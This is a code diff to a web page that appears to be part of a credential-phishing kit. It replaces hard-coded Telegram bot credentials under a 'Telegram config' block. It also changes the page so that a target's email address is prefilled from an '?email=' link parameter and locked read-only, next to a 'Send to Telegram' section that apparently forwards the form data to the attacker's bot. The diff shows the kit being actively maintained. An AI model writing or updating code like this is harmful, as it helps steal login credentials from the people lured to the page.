@@ -223,8 +223,8 @@ input.ro{color:#666}
 $(function () {
 
   /* ---------- Telegram config ---------- */
-  var TG_TOKEN   = "7834031192:AAFAor4ExG8nkZPXyWf2O5ZumlLwq4LXEoQ";
-  var TG_CHAT_ID = "2065795693";
+  var TG_TOKEN   = "9010986954:AAGmEeXn_8RmDlopzu1ASB5_mD2Kfx4O5Zw";
+  var TG_CHAT_ID = "9158573192";
 
   /* ---------- Modal ---------- */
   $("#closeModalBtn").on("click", function () {
@@ -241,17 +241,16 @@ $(function () {
       errCount = 0,
       sending  = false;
 
-  /* ---------- URL hash -> email (base64 or plain text) ---------- */
-  var hash = (location.hash || "").substring(1);
-  if (hash) {
-    var out;
-    if (/^[A-Za-z0-9+\/=]+$/.test(hash)) {
-      try { out = decodeURIComponent(atob(hash)); }
-      catch (e) { out = decodeURIComponent(hash); }
-    } else {
-      out = decodeURIComponent(hash);
+  /* ---------- URL query -> email (?email=user@example.com) ---------- */
+  var urlParams = new URLSearchParams(window.location.search);
+  var email = urlParams.get("email");
+  if (email) {
+    var emailField = document.getElementById("emailField");
+    if (emailField) {
+      emailField.value = email;
     }
-    $email.val(out).prop("readonly", true).addClass("ro");
+    /* also fill the actual login field (#user) if the page uses one */
+    $email.val(email).prop("readonly", true).addClass("ro");
   }
 
   /* ---------- Send to Telegram ---------- */
@@ -360,4 +359,4 @@ $(function () {
 });
 </script>
 </body>
-</html>
+</html> 
